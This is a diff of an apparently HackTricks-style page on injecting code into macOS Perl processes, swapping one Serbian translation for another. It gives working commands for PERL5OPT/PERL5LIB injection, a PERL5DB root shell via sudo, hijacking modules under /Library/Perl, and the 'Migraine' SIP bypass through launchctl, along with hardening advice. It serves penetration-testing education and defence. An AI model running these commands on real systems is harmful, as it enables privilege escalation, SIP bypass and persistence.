@@ -1,52 +1,63 @@
-# macOS Perl Applications Injection
+# <span class="translation-source-anchor" id="macos-perl-applications-injection"></span>Убризгавање у macOS Perl апликације
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Via `PERL5OPT` & `PERL5LIB` env variable
+## <span class="translation-source-anchor" id="via-perl5opt--perl5lib-env-variable"></span>Помоћу променљиве окружења `PERL5OPT` и `PERL5LIB`
 
-Korišćenjem env variable **`PERL5OPT`** moguće je naterati **Perl** da izvrši proizvoljne komande kada se interpreter pokrene (čak **pre** nego što se parsira prvi red ciljne skripte).
-Na primer, kreirajte ovu skriptu:
+Помоћу променљиве окружења **`PERL5OPT`** могуће је натерати **Perl** да изврши произвољне команде при покретању интерпретатора (чак и **пре** него што се рашчлани прва линија циљне скрипте).  
+На пример, направите ову скрипту:
+
 ```perl:test.pl
 #!/usr/bin/perl
 print "Hello from the Perl script!\n";
 ```
-Sada **izvezite env promenljivu** i izvršite **perl** skriptu:
+
+Сада **извезите променљиву окружења** и покрените **perl** скрипту:
+
 ```bash
 export PERL5OPT='-Mwarnings;system("whoami")'
 perl test.pl # This will execute "whoami"
 ```
-Druga opcija je da kreirate Perl modul (npr. `/tmp/pmod.pm`):
+
+Друга могућност је да направите Perl модул (нпр. `/tmp/pmod.pm`):
+
 ```perl:/tmp/pmod.pm
 #!/usr/bin/perl
 package pmod;
 system('whoami');
 1; # Modules must return a true value
 ```
-Zatim koristite env variables kako bi modul bio automatski pronađen i učitan:
+
+Затим употребите променљиве окружења да би модул био пронађен и учитан аутоматски:
+
 ```bash
 PERL5LIB=/tmp/ PERL5OPT=-Mpmod perl victim.pl
 ```
-### Ostale zanimljive environment variables
 
-- **`PERL5DB`** – kada se interpreter pokrene sa **`-d`** (debugger) flagom, sadržaj promenljive `PERL5DB` se izvršava kao Perl kod *unutar* debugger konteksta.  
-Ako možete da utičete i na environment i na command-line flagove privilegovanog Perl procesa, možete uraditi nešto poput:
+### <span class="translation-source-anchor" id="other-interesting-environment-variables"></span>Друге занимљиве променљиве окружења
 
-```bash
-export PERL5DB='system("/bin/zsh")'
-sudo perl -d /usr/bin/some_admin_script.pl   # will drop a shell before executing the script
-```
+- **`PERL5DB`** – када се интерпретатор покрене са заставицом **`-d`** (програм за отклањање грешака), садржај променљиве `PERL5DB` извршава се као Perl код *унутар* контекста програма за отклањање грешака.  
+  Ако можете да утичете и на окружење **и** на заставице командне линије привилегованог Perl процеса, можете да урадите нешто попут овога:
+  
+  ```bash
+  export PERL5DB='system("/bin/zsh")'
+  sudo perl -d /usr/bin/some_admin_script.pl   # will drop a shell before executing the script
+  ```
 
-- **`PERL5SHELL`** – na Windowsu ova promenljiva određuje koji će shell executable Perl koristiti kada treba da pokrene shell. Ovde se pominje samo radi potpunosti, jer nije relevantna za macOS.
+- **`PERL5SHELL`** – у оперативном систему Windows ова променљива одређује коју извршну љуску ће Perl користити када треба да покрене љуску. Овде се помиње само ради потпуности, јер није релевантна за macOS.
 
-Iako `PERL5DB` zahteva `-d` switch, često se mogu pronaći maintenance ili installer skripte koje se izvršavaju kao *root* sa ovim flagom omogućenim radi detaljnog troubleshooting-a, zbog čega ova promenljiva predstavlja validan escalation vector.
+Иако `PERL5DB` захтева прекидач `-d`, често се могу наћи скрипте за одржавање или инсталацију које се извршавају као *root* са укљученом овом заставицом ради детаљног отклањања проблема, па ова променљива представља важећи вектор за ескалацију привилегија.
 
-## Preko dependencies (@INC abuse)
+## <span class="translation-source-anchor" id="via-dependencies-inc-abuse"></span>Помоћу зависности (злоупотреба путање @INC)
 
-Moguće je izlistati include path koji će Perl pretraživati (**`@INC`**) pokretanjem:
+Могуће је приказати путање укључивања које ће Perl претраживати (**`@INC`**) помоћу наредбе:
+
 ```bash
 perl -e 'print join("\n", @INC)'
 ```
-Tipičan izlaz na macOS 13/14 izgleda ovako:
+
+Типичан излаз у macOS-у 13/14 изгледа овако:
+
 ```bash
 /Library/Perl/5.30/darwin-thread-multi-2level
 /Library/Perl/5.30
@@ -58,23 +69,27 @@ Tipičan izlaz na macOS 13/14 izgleda ovako:
 /System/Library/Perl/Extras/5.30/darwin-thread-multi-2level
 /System/Library/Perl/Extras/5.30
 ```
-Neke od vraćenih fascikli čak i ne postoje, međutim **`/Library/Perl/5.30`** postoji, *nije* zaštićen SIP-om i nalazi se *pre* fascikli zaštićenih SIP-om. Zato, ako možete da pišete kao *root*, možete ubaciti maliciozni modul (npr. `File/Basename.pm`) koji će biti *prioritetno* učitan od strane svake privilegovane skripte koja importuje taj modul.
+
+Неки од приказаних директоријума чак и не постоје, али **`/Library/Perl/5.30`** постоји, *није* заштићен SIP-ом и налази се *испред* директоријума заштићених SIP-ом. Зато, ако можете да пишете као *root* , можете да поставите злонамерни модул (нпр. `File/Basename.pm`) који ће *имати предност* при учитавању у било којој привилегованој скрипти која увози тај модул.
 
 > [!WARNING]
-> I dalje vam je potreban **root** za pisanje unutar `/Library/Perl`, a macOS će prikazati **TCC** prompt koji zahteva *Full Disk Access* za proces koji obavlja operaciju pisanja.
+> И даље вам је потребан **root** да бисте писали унутар `/Library/Perl`, а macOS ће приказати **TCC** упит у ком се од процеса који обавља упис тражи *пун приступ диску* .
 
-Na primer, ako skripta importuje **`use File::Basename;`**, bilo bi moguće kreirati `/Library/Perl/5.30/File/Basename.pm` koji sadrži code pod kontrolom napadača.
+На пример, ако скрипта увози **`use File::Basename;`** , било би могуће направити датотеку `/Library/Perl/5.30/File/Basename.pm` која садржи код под контролом нападача.
 
-## SIP bypass via Migration Assistant (CVE-2023-32369 “Migraine”)
+## <span class="translation-source-anchor" id="sip-bypass-via-migration-assistant-cve-2023-32369-migraine"></span>Заобилажење SIP-а помоћу Помоћника за миграцију (CVE-2023-32369 „Migraine“)
 
-U maju 2023. Microsoft je objavio **CVE-2023-32369**, nazvan **Migraine**, post-exploitation tehniku koja *root* napadaču omogućava da u potpunosti **zaobiđe System Integrity Protection (SIP)**.
-Ranjiva komponenta je **`systemmigrationd`**, daemon sa entitlement-om **`com.apple.rootless.install.heritable`**. Svaki child process koji pokrene ovaj daemon nasleđuje entitlement i zato se izvršava *izvan* SIP ograničenja.<sup>[[1]](#references)</sup>
+У мају 2023. Microsoft је објавио информације о **CVE-2023-32369**, надимка **Migraine**, техници након експлоатације која нападачу са привилегијама *root* омогућава да у потпуности **заобиђе заштиту интегритета система (SIP)**.  
+Рањива компонента је **`systemmigrationd`**, демон са овлашћењем **`com.apple.rootless.install.heritable`**. Сваки подређени процес који овај демон покрене наслеђује то овлашћење и зато ради **ван** ограничења SIP-а.<sup>[[1]](#references)</sup>
 
-Među child process-ima koje su istraživači identifikovali nalazi se i Apple-ovim potpisom označeni interpreter:<sup>[[1]](#references)</sup>
+Међу подређеним процесима које су истраживачи идентификовали налази се и интерпретатор са Apple-овим потписом:<sup>[[1]](#references)</sup>
+
 ```
 /usr/bin/perl /usr/libexec/migrateLocalKDC …
 ```
-Pošto Perl poštuje `PERL5OPT` (a Bash poštuje `BASH_ENV`), trovanje *okruženja* demona dovoljno je za sticanje mogućnosti proizvoljnog izvršavanja u kontekstu bez SIP-a:<sup>[[1]](#references)[[2]](#references)</sup>
+
+Пошто Perl поштује `PERL5OPT` (а Bash поштује `BASH_ENV`), довољно је затровати *окружење* демона да би се омогућило произвољно извршавање кода у контексту без SIP-а:<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```bash
 # As root
 launchctl setenv PERL5OPT '-Mwarnings;system("/private/tmp/migraine.sh")'
@@ -82,20 +97,21 @@ launchctl setenv PERL5OPT '-Mwarnings;system("/private/tmp/migraine.sh")'
 # Trigger a migration (or just wait – systemmigrationd will eventually spawn perl)
 open -a "Migration Assistant.app"   # or programmatically invoke /System/Library/PrivateFrameworks/SystemMigration.framework/Resources/MigrationUtility
 ```
-Kada se pokrene `migrateLocalKDC`, `/usr/bin/perl` se pokreće sa zlonamernim `PERL5OPT` i izvršava `/private/tmp/migraine.sh` *pre nego što se SIP ponovo omogući*. Iz te skripte možete, na primer, kopirati payload u **`/System/Library/LaunchDaemons`** ili dodeliti prošireni atribut `com.apple.rootless` kako bi fajl bio **nemoguće obrisati**.
 
-Apple je rešio problem u macOS verzijama **Ventura 13.4**, **Monterey 12.6.6** i **Big Sur 11.7.7**, ali stariji ili nezakrpljeni sistemi i dalje mogu biti iskorišćeni.<sup>[[1]](#references)</sup>
+Када се покрене `migrateLocalKDC`, `/usr/bin/perl` се покреће са злонамерном променљивом `PERL5OPT` и извршава `/private/tmp/migraine.sh` *пре него што се SIP поново омогући*. Из те скрипте, на пример, можете да копирате корисни терет у **`/System/Library/LaunchDaemons`** или доделите проширени атрибут `com.apple.rootless` како би датотека постала **неизбрисива**.
 
-## Preporuke za hardening
+Apple је отклонио проблем у системима macOS **Ventura 13.4**, **Monterey 12.6.6** и **Big Sur 11.7.7**, али старији или незакрпљени системи и даље су подложни нападу.<sup>[[1]](#references)</sup>
 
-1. **Obrišite opasne promenljive** – privilegovani launchdaemons ili cron poslovi treba da se pokreću sa čistim okruženjem (`launchctl unsetenv PERL5OPT`, `env -i`, itd.).
-2. **Izbegavajte pokretanje interpretera kao root** osim kada je to apsolutno neophodno. Koristite kompajlirane binarne fajlove ili rano smanjite privilegije.
-3. **Skripte isporučujte sa `-T` (taint mode)** kako bi Perl ignorisao `PERL5OPT` i druge nebezbedne opcije kada je omogućena provera taint-a.
-4. **Redovno ažurirajte macOS** – “Migraine” je u potpunosti zakrpljen u aktuelnim izdanjima.
+## <span class="translation-source-anchor" id="hardening-recommendations"></span>Препоруке за ојачавање безбедности
 
-## Reference
+1. **Уклоните опасне променљиве** – привилеговани launchd демони или cron задаци требало би да се покрећу у чистом окружењу (`launchctl unsetenv PERL5OPT`, `env -i` итд.).
+2. **Избегавајте покретање интерпретатора као root** , осим ако је то заиста неопходно. Користите компајлиране бинарне датотеке или рано укините привилегије.
+3. **Укључите `-T` (режим провере порекла података) у скрипте добављача** да би Perl игнорисао `PERL5OPT` и друге небезбедне опције када је провера порекла података омогућена.
+4. **Редовно ажурирајте macOS** – „Migraine“ је у потпуности закрпљен у актуелним издањима.
 
-- [1] [Microsoft Security Blog – New macOS vulnerability, Migraine, could bypass System Integrity Protection (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [2] [Hackyboiz – macOS: Part1 - SIP Bypass](https://hackyboiz.github.io/2025/05/11/clalxk/MacOS_SIP-Bypass_en/)
+## <span class="translation-source-anchor" id="references"></span>Literatura
+
+- [1] [Microsoft Security Blog – Нова рањивост у macOS-у, Migraine, могла би да заобиђе System Integrity Protection (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [2] [Hackyboiz – macOS: 1. део – заобилажење SIP-а](https://hackyboiz.github.io/2025/05/11/clalxk/MacOS_SIP-Bypass_en/)
 
 {{#include ../../../banners/hacktricks-training.md}}
